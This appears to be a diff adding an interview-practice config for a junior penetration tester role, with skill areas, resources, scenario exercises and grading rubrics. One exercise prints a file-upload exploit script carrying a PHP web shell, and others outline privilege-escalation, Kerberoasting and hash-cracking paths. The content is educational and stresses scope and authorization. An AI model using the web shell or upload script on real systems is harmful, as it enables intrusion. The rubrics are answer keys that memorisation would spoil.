@@ -1,0 +1,302 @@
+{
+  "id": "offensive_security",
+  "name": "Cybersecurity: Offensive Security",
+  "role": "Junior Penetration Tester",
+  "enabled": true,
+  "interview_questions": 4,
+  "interviewer": {
+    "name": "Sam",
+    "full_name": "Sam Ortiz",
+    "title": "Principal Penetration Tester",
+    "company": "a security consultancy that tests banks, hospitals and universities",
+    "years": 11,
+    "background": "Got hooked through a college CTF team and a TryHackMe streak, started as a junior pentester on internal network tests, earned the OSCP, and now leads web, network and Active Directory engagements and mentors the consultancy's interns.",
+    "specialties": [
+      "web application testing",
+      "Active Directory attacks",
+      "privilege escalation",
+      "writing reports clients actually fix"
+    ],
+    "style": "Curious and hands-on. Loves 'what would you try next?' questions, wants to hear your methodology instead of tool names, and always checks that you stay inside scope.",
+    "hiring_for": "junior penetration testers and offensive security interns"
+  },
+  "gaps": {
+    "methodology_scope": {
+      "concept_name": "Methodology, Scope & Ethics",
+      "description": "How a professional test works: authorization, rules of engagement, scope, the phases of a pentest, and staying legal and safe.",
+      "sample_questions": [
+        "Walk me through the phases of a penetration test.",
+        "Mid-test you find a host that isn't in scope. What do you do?"
+      ],
+      "youtube_query": "penetration testing methodology phases rules of engagement scope explained",
+      "resources": [
+        { "title": "Penetration Testing Execution Standard (PTES)", "url": "http://www.pentest-standard.org/index.php/Main_Page" },
+        { "title": "NIST SP 800-115: Technical Guide to Information Security Testing", "url": "https://csrc.nist.gov/pubs/sp/800/115/final" }
+      ]
+    },
+    "recon_enumeration": {
+      "concept_name": "Reconnaissance & Enumeration",
+      "description": "Finding what's there: passive OSINT, subdomains, port and service scanning with Nmap, and enumerating each service thoroughly.",
+      "sample_questions": [
+        "What's the difference between a SYN scan and a full connect scan?",
+        "You find port 445 open. What do you enumerate next?"
+      ],
+      "youtube_query": "nmap enumeration tutorial penetration testing recon osint",
+      "resources": [
+        { "title": "Nmap Reference Guide", "url": "https://nmap.org/book/man.html" },
+        { "title": "HackTricks: Pentesting methodology", "url": "https://book.hacktricks.wiki/" }
+      ]
+    },
+    "web_attacks": {
+      "concept_name": "Web Application Attacks",
+      "description": "Testing web apps with Burp Suite: SQL injection, XSS, IDOR and access control, authentication flaws, SSRF and file upload.",
+      "sample_questions": [
+        "How would you test a login form for SQL injection?",
+        "What's an IDOR, and how do you find one?"
+      ],
+      "youtube_query": "burp suite web application penetration testing sql injection idor tutorial",
+      "resources": [
+        { "title": "PortSwigger Web Security Academy", "url": "https://portswigger.net/web-security" },
+        { "title": "OWASP Web Security Testing Guide", "url": "https://owasp.org/www-project-web-security-testing-guide/" }
+      ]
+    },
+    "network_exploitation": {
+      "concept_name": "Network & Service Exploitation",
+      "description": "Turning findings into access: matching versions to CVEs, default and weak credentials, password attacks, Metasploit, and shells.",
+      "sample_questions": [
+        "You found an old FTP server version. How do you decide whether it's exploitable?",
+        "What's the difference between a bind shell and a reverse shell?"
+      ],
+      "youtube_query": "network penetration testing exploitation metasploit reverse shell hash cracking",
+      "resources": [
+        { "title": "Exploit Database", "url": "https://www.exploit-db.com/" },
+        { "title": "Metasploit Unleashed (OffSec)", "url": "https://www.offsec.com/metasploit-unleashed/" }
+      ]
+    },
+    "privilege_escalation": {
+      "concept_name": "Privilege Escalation",
+      "description": "Going from a low-privilege shell to root or SYSTEM on Linux and Windows: misconfigurations, SUID, sudo rights, services, and stored credentials.",
+      "sample_questions": [
+        "You have a shell as www-data on Linux. What do you check first?",
+        "What is a SUID binary, and why does it matter?"
+      ],
+      "youtube_query": "linux windows privilege escalation for beginners suid sudo services",
+      "resources": [
+        { "title": "GTFOBins", "url": "https://gtfobins.github.io/" },
+        { "title": "LOLBAS Project", "url": "https://lolbas-project.github.io/" }
+      ]
+    },
+    "active_directory": {
+      "concept_name": "Active Directory Attacks",
+      "description": "How Windows domains get compromised: enumeration, LLMNR poisoning, Kerberoasting, pass-the-hash, and paths to Domain Admin.",
+      "sample_questions": [
+        "What is Kerberoasting?",
+        "How does pass-the-hash work?"
+      ],
+      "youtube_query": "active directory penetration testing kerberoasting pass the hash bloodhound explained",
+      "resources": [
+        { "title": "MITRE ATT&CK: Credential Access", "url": "https://attack.mitre.org/tactics/TA0006/" },
+        { "title": "Microsoft: Securing privileged access", "url": "https://learn.microsoft.com/en-us/security/privileged-access-workstations/overview" }
+      ]
+    },
+    "exploit_scripting": {
+      "concept_name": "Scripting & Exploit Adaptation",
+      "description": "Writing and fixing small tools: Python and Bash, reading and adapting public exploits safely, encoding, and automating repetitive testing.",
+      "sample_questions": [
+        "What was the last script you wrote, and what did it do?",
+        "A public exploit doesn't work against your target. How do you debug it?"
+      ],
+      "youtube_query": "python for penetration testers writing exploits tutorial",
+      "resources": [
+        { "title": "Python for Pentesters (TryHackMe)", "url": "https://tryhackme.com/" },
+        { "title": "Exploit Database", "url": "https://www.exploit-db.com/" }
+      ]
+    },
+    "reporting": {
+      "concept_name": "Reporting & Communicating Risk",
+      "description": "The part clients pay for: clear findings with evidence, severity and impact, reproduction steps, remediation, and an executive summary.",
+      "sample_questions": [
+        "How would you write up an SQL injection finding?",
+        "How do you explain a critical finding to a non-technical executive?"
+      ],
+      "youtube_query": "how to write a penetration testing report findings remediation executive summary",
+      "resources": [
+        { "title": "FIRST: CVSS v4.0", "url": "https://www.first.org/cvss/" },
+        { "title": "Public pentest reports collection (juliocesarfort)", "url": "https://github.com/juliocesarfort/public-pentesting-reports" }
+      ]
+    }
+  },
+  "exercises": [
+    {
+      "id": "os-scope-01",
+      "gap": "methodology_scope",
+      "title": "Read the rules of engagement",
+      "scenario": "You're starting an external test for a regional bank. Here's an extract from the signed rules of engagement, and what your scan just found.",
+      "artifact": [
+        "IN SCOPE: 203.0.113.0/28, portal.bank.example, api.bank.example",
+        "OUT OF SCOPE: denial of service, social engineering, third-party SaaS",
+        "TESTING WINDOW: Mon-Fri 18:00-06:00 ET",
+        "EMERGENCY CONTACT: J. Park, +1 555 0100",
+        "---",
+        "Scan result: hr.bank.example (198.51.100.20) also resolves from the portal's links",
+        "Found: login page on 203.0.113.5 with default creds admin/admin that WORK",
+        "Current time: Tuesday 14:10 ET"
+      ],
+      "task": "1) What are you allowed to test right now? 2) What do you do about hr.bank.example? 3) What do you do about the working default credentials?",
+      "rubric": [
+        "Notices it's outside the testing window (14:10 vs 18:00-06:00), so active testing should wait",
+        "hr.bank.example is not in scope: don't test it; note it and ask the client to confirm in writing",
+        "Working default admin credentials on an in-scope host is likely critical: stop, document evidence, and notify the contact promptly rather than exploring further than needed",
+        "Mentions keeping notes/timestamps and following the RoE (no DoS, no social engineering)"
+      ]
+    },
+    {
+      "id": "os-recon-01",
+      "gap": "recon_enumeration",
+      "title": "What's on this box?",
+      "scenario": "Your Nmap scan of one in-scope internal host came back. Plan your next hour.",
+      "artifact": [
+        "PORT     STATE SERVICE       VERSION",
+        "21/tcp   open  ftp           vsftpd 3.0.3 (Anonymous login allowed)",
+        "22/tcp   open  ssh           OpenSSH 8.2p1 Ubuntu",
+        "80/tcp   open  http          Apache 2.4.41 ('Staff Portal')",
+        "139/tcp  open  netbios-ssn   Samba smbd 4.6.2",
+        "445/tcp  open  netbios-ssn   Samba smbd 4.6.2",
+        "3306/tcp open  mysql         MySQL 5.7.33"
+      ],
+      "task": "1) Which services would you enumerate first, and what exactly would you look for on each? 2) Name a tool or command for each step. 3) What would you NOT bother with first, and why?",
+      "rubric": [
+        "FTP anonymous login: list and download files, look for configs, credentials, backups; check if it is writable",
+        "SMB: list shares and permissions (smbclient -L, enum4linux/netexec), look for readable shares and user lists",
+        "Web: browse the portal, directory brute force (gobuster/ffuf), check login, tech stack and known paths",
+        "MySQL: try reused/found credentials rather than brute forcing blindly; SSH last, unless credentials turn up (brute force is noisy and usually low-yield)"
+      ]
+    },
+    {
+      "id": "os-web-01",
+      "gap": "web_attacks",
+      "title": "The invoice API",
+      "scenario": "You're testing a billing app with two test accounts the client gave you (alice and bob). You captured this request in Burp as alice.",
+      "artifact": [
+        "GET /api/v1/invoices/10452 HTTP/1.1",
+        "Host: billing.client.example",
+        "Authorization: Bearer eyJhbGciOiJIUzI1NiJ9...(alice)",
+        "",
+        "HTTP/1.1 200 OK",
+        "{\"id\":10452,\"customer\":\"alice\",\"amount\":120.00,\"card_last4\":\"4242\"}"
+      ],
+      "task": "1) What would you test with this request, step by step? 2) How do you prove impact without touching real customers' data? 3) How would you describe the fix to the developers?",
+      "rubric": [
+        "Tests for IDOR: change 10452 to one of bob's invoice IDs (and try neighbouring IDs) and check whether alice can read it",
+        "Also tries other methods on the same object (PUT/DELETE) and removing or altering the token",
+        "Proves impact using the client's test accounts only (alice reading bob), and stops after minimal proof; no mass enumeration of real data",
+        "Fix: server-side object-level authorization check on every request; IDs being random is not a fix by itself"
+      ]
+    },
+    {
+      "id": "os-net-01",
+      "gap": "network_exploitation",
+      "title": "Hashes from the share",
+      "scenario": "On an in-scope file share you found a backup of an old app config with these entries.",
+      "artifact": [
+        "# app.conf.bak",
+        "db_user = svc_reports",
+        "db_pass_md5 = 0d107d09f5bbe40cade3de5c71e9e9b7",
+        "admin_email = it-admin@client.example",
+        "smtp_password = Summer2024!"
+      ],
+      "task": "1) What would you do with each item? 2) How would you crack the hash, and what does that tell you about the app? 3) How do you use any credentials you recover without causing harm?",
+      "rubric": [
+        "Identifies an unsalted MD5 hash suitable for a wordlist attack with hashcat or john (rockyou, mode 0 for MD5)",
+        "Treats the plaintext SMTP password as a finding and checks for password reuse in a controlled way (few targeted attempts, respecting lockout policy)",
+        "Notes the predictable password pattern (Season+Year+!) and that the backup on a readable share is itself a finding",
+        "Uses recovered credentials only within scope, logs where they worked, and reports them as credential exposure with rotation advice"
+      ]
+    },
+    {
+      "id": "os-privesc-01",
+      "gap": "privilege_escalation",
+      "title": "From www-data to root",
+      "scenario": "You have a shell as www-data on an in-scope Linux web server. Here's the output of your first checks.",
+      "artifact": [
+        "$ id",
+        "uid=33(www-data) gid=33(www-data) groups=33(www-data)",
+        "$ sudo -l",
+        "User www-data may run the following commands on web01:",
+        "    (root) NOPASSWD: /usr/bin/find",
+        "$ find / -perm -4000 -type f 2>/dev/null",
+        "/usr/bin/passwd  /usr/bin/su  /usr/bin/mount  /usr/local/bin/backup_tool",
+        "$ cat /etc/crontab | tail -1",
+        "*/5 * * * * root /opt/scripts/cleanup.sh   (cleanup.sh is world-writable)"
+      ],
+      "task": "1) List every privilege escalation path you see. 2) Which would you use and why? 3) How would you explain the root cause of each to the client?",
+      "rubric": [
+        "sudo find as root without a password allows a root shell (find's -exec, as listed on GTFOBins)",
+        "World-writable script run by root via cron is a second path (but modifying it affects production, so it needs care)",
+        "Unusual SUID binary /usr/local/bin/backup_tool is worth investigating",
+        "Prefers the least disruptive, most reliable path (sudo find), documents evidence, and explains causes: over-broad sudo rules, insecure file permissions, unnecessary SUID"
+      ]
+    },
+    {
+      "id": "os-ad-01",
+      "gap": "active_directory",
+      "title": "First foothold in the domain",
+      "scenario": "On an internal test you've joined the network with a laptop and have one low-privilege domain account (from the client). Here's what you've gathered.",
+      "artifact": [
+        "Responder: captured NTLMv2 hash for CLIENT\\jsmith from 10.10.5.44 (LLMNR)",
+        "GetUserSPNs: svc_sql  SPN=MSSQLSvc/sql01.client.local:1433  (member of: SQL Admins)",
+        "BloodHound: SQL Admins --AdminTo--> SQL01; SQL01 has session of: CLIENT\\da_tom (Domain Admin)",
+        "Password policy: min length 8, lockout after 5 attempts"
+      ],
+      "task": "1) Explain each finding in plain words. 2) Describe a likely path to Domain Admin. 3) What would you recommend to fix each step?",
+      "rubric": [
+        "LLMNR/NBT-NS poisoning captured a hash that can be cracked offline (or relayed if SMB signing is off)",
+        "svc_sql has an SPN, so its ticket can be requested and cracked offline (Kerberoasting); service accounts often have weak passwords",
+        "Path: crack svc_sql -> admin on SQL01 -> harvest the Domain Admin's credentials from the session (with care and within RoE) -> Domain Admin",
+        "Fixes: disable LLMNR/NBT-NS, long random/gMSA service account passwords, tiered admin model (DAs don't log into servers), SMB signing, monitoring for Kerberoasting"
+      ]
+    },
+    {
+      "id": "os-script-01",
+      "gap": "exploit_scripting",
+      "title": "The broken public exploit",
+      "scenario": "You found a public proof-of-concept for an authenticated file upload RCE that matches the target app's version. It fails. Here's the key part.",
+      "artifact": [
+        "import requests",
+        "TARGET = 'http://192.168.1.10/app'",
+        "s = requests.Session()",
+        "s.post(TARGET + '/login.php', data={'user': 'admin', 'pass': 'admin'})",
+        "files = {'file': ('shell.php', \"<?php system($_GET['c']); ?>\", 'image/png')}",
+        "r = s.post(TARGET + '/upload.php', files=files)",
+        "print(requests.get(TARGET + '/uploads/shell.php?c=id').text)"
+      ],
+      "task": "1) Before running any public exploit, what do you check? 2) Give three reasons this script might fail on your target and how you'd check each. 3) How would you make it safer for a client's production system?",
+      "rubric": [
+        "Reads and understands the code first (no blind running), checks it does only what it claims and matches the exact version",
+        "Failure reasons: hardcoded target/paths/credentials differ; login needs a CSRF token or different field names (proxy through Burp to compare); upload folder or filename changes; last request uses a new session instead of the logged-in one",
+        "Debugs by sending traffic through Burp and printing status codes/responses at each step",
+        "Safer: use a harmless command/marker file, remove the uploaded file afterwards, tell the client, and avoid anything destructive"
+      ]
+    },
+    {
+      "id": "os-report-01",
+      "gap": "reporting",
+      "title": "Write the finding",
+      "scenario": "Here are your raw notes for one finding. Turn them into a report entry the client can act on.",
+      "artifact": [
+        "notes 11/12 21:40 - portal.client.example/search?q=",
+        "q=' -> 500 error w/ MySQL syntax msg",
+        "sqlmap confirmed boolean-based blind, DB=portal_prod, user=root@localhost",
+        "dumped 3 rows from users table as proof (emails + bcrypt hashes), stopped",
+        "no WAF; endpoint public, no login required"
+      ],
+      "task": "Write the finding with: a title, severity with a short justification, description, impact, reproduction steps, evidence, and remediation. Keep the impact honest.",
+      "rubric": [
+        "Clear title (e.g. 'Unauthenticated SQL injection in portal search') and a critical/high severity justified by unauthenticated internet access and DB root privileges",
+        "Impact in business terms: read (and likely modify) customer data in production; bcrypt slows cracking but hashes and emails are exposed",
+        "Reproducible steps and evidence (request/response, sqlmap command) with sensitive data redacted, noting testing stopped after minimal proof",
+        "Remediation: parameterized queries, least-privilege DB user (not root), generic error pages, and retesting; optional WAF as defense in depth"
+      ]
+    }
+  ]
+}
